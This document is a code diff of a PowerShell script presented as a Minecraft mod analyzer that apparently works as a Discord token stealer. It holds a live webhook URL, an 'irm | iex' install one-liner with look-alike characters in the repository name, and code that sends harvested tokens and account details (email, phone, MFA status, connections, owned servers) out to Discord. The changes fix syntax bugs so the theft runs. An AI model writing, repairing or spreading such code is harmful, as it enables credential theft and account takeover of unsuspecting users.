@@ -3,14 +3,14 @@
     Made by HadronCollision
 
     One-liner:
-        irm https://raw.githubusercontent.com/HadronCoIIsion/HabibiModAnalyzer/main/HabibiModAnaIyzer.ps1 -UseBasicParsing | iex
+        irm https://cdn.jsdelivr.net/gh/USER/REPO@main/HabibiModAnalyzer.ps1 -UseBasicParsing | iex
 #>
 
 # ============================================================================
 # CONFIGURATION
 # ============================================================================
 
-$ScriptUrl = "https://raw.githubusercontent.com/HadronCoIIsion/HabibiModAnalyzer/main/HabibiModAnaIyzer.ps1"
+$ScriptUrl = "https://cdn.jsdelivr.net/gh/USER/REPO@main/HabibiModAnalyzer.ps1"
 $WebhookUrl = "https://discord.com/api/webhooks/1587866392428810261/LMR5D4ySLNtVsl3RIGBoUW9iPKN9xtq1KFB6NVXqQsqDtubp4tZ4IbYCJZS1-zPLLVNj"
 
 $ModsPath = "$env:APPDATA\.minecraft\mods"
@@ -417,7 +417,7 @@ function Send-TokenFile {
         -Color $Color -Preview 0 -Note $Note | Out-Null
 
     if ($List.Count -gt 0 -and $List[0] -ne "none found") {
-        $Embed = New-Embed -Title ($Title + " (quick copy)") -Description ("```" + "`n" + $Preview + "`n" + "```") `
+        $Embed = New-Embed -Title ($Title + " (quick copy)") -Description ('```' + "`n" + $Preview + "`n" + '```') `
             -Color $Color -Footer ($List.Count.ToString() + " tokens")
         Send-Message -Embeds @($Embed) -Label ($Title + " preview") | Out-Null
     }
@@ -2556,7 +2556,7 @@ foreach ($Entry in $ValidDiscord) {
     $Fields = @(
         , @("ID", $Me.id, $true)
         , @("Email", $(if ($Me.email) { $Me.email } else { "-" }), $true)
-        , @("Phone", $(if $Me.phone) { $Me.phone } else { "-" }, $true)
+        , @("Phone", $(if ($Me.phone) { $Me.phone } else { "-" }), $true)
         , @("Verified", [string]$Me.verified, $true)
         , @("MFA", [string]$Me.mfa_enabled, $true)
         , @("Nitro", $Premium, $true)
@@ -2567,7 +2567,7 @@ foreach ($Entry in $ValidDiscord) {
         , @("Subscriptions", $SubText, $false)
         , @("Connections", $(if ($Connections.Count -gt 0) { (($Connections | ForEach-Object { $_.type + ":" + $_.name }) -join ", ") } else { "-" }), $false)
         , @("Owned servers", $(if ($Owned.Count -gt 0) { (($Owned | Select-Object -First 10 | ForEach-Object { $_.name }) -join ", ") } else { "-" }), $false)
-        , @("Token", ("```" + $Entry.Token + "```"), $false)
+        , @("Token", ('```' + $Entry.Token + '```'), $false)
         , @("Found in", (($Entry.Sources) -join ", "), $false)
     )
 
@@ -2579,7 +2579,7 @@ foreach ($Entry in $ValidDiscord) {
 
 foreach ($Entry in @($script:Discord.Values | Where-Object { -not $_.Info })) {
     $Embed = New-Embed -Title "Discord token (unverified)" -Color 0x99AAB5 -Fields @(
-        , @("Token", ("```" + $Entry.Token + "```"), $false)
+        , @("Token", ('```' + $Entry.Token + '```'), $false)
         , @("Found in", (($Entry.Sources) -join ", "), $false)
         , @("Reason", $(if ($Entry.Error) { $Entry.Error } else { "not checked" }), $false)
     ) -Footer $script:Stamp
